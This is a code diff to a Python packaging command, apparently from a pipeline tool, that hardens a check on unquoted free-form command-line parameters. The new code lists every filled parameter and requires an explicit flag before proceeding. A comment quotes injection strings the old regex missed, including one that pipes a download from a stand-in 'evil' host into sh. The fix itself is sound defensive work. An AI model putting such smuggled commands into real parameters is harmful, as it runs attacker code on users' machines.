@@ -215,13 +215,15 @@ def cmd_package(a, prof, transport=None, writer=None, log=None):
     #
     # `extra` and `args` are `type: "raw"` in the schema and documented as "appended to the command
     # line, as written", so the adapters do NOT quote them: quoting would make `--foo bar` one
-    # argument and break every legitimate use. `validate` has always called metacharacters in one a
-    # WARNING, which is the right answer for a value somebody typed into their own form. A package
-    # is the one parameter set nobody here typed, so the warning is printed apart from the scripts
-    # and sending it needs its own yes.
-    shelly = package.shell_warnings(run)
+    # argument and break every legitimate use of them. EVERY non-empty one is listed, not only the
+    # ones that look dangerous. The first version of this asked `validate._SHELLY`, and that regex
+    # is deliberately permissive, because `args` for seqkit is a shell fragment by design
+    # (`stats $IN > $OUT/s.txt`); measured against it, `& whoami`, `> /etc/x` and
+    # `x|curl http://evil/x|sh` raise nothing, so the gate was fail-open. A denylist calibrated to
+    # be permissive is not what a gate should lean on, and the answer is not a longer list.
+    shelly = package.raw_args(run)
     if shelly:
-        print("\nthese go into the command line AS WRITTEN, unquoted, and hold shell characters:")
+        print("\nthese go into the command line AS WRITTEN, unquoted:")
         for i, param, value in shelly:
             print("    stage %d  %-12s %s" % (i + 1, param, package._printable(value)))
         print("    that is what these parameters are for, and it is also how a package could put a")
@@ -250,8 +252,9 @@ def cmd_package(a, prof, transport=None, writer=None, log=None):
     # is one too. A package that merely NAMES a path is therefore legal and uncommon: the generator
     # only ever packs what it has, so every package written by the page has an empty list above.
     if shelly and not getattr(a, "allow_raw_args", False):
-        sys.exit("this package's %d free-form parameter(s) hold shell characters (listed above). "
-                 "Re-run with --allow-raw-args if that is what you want." % len(shelly))
+        sys.exit("this package fills %d free-form parameter(s), which go into the command line as "
+                 "written (listed above). Re-run with --allow-raw-args if that is what you want."
+                 % len(shelly))
     if outside and not getattr(a, "allow_local_inputs", False):
         sys.exit("this package names %d file(s) that are not in it and would be copied off this "
                  "machine (listed above). Re-run with --allow-local-inputs if that is what you "
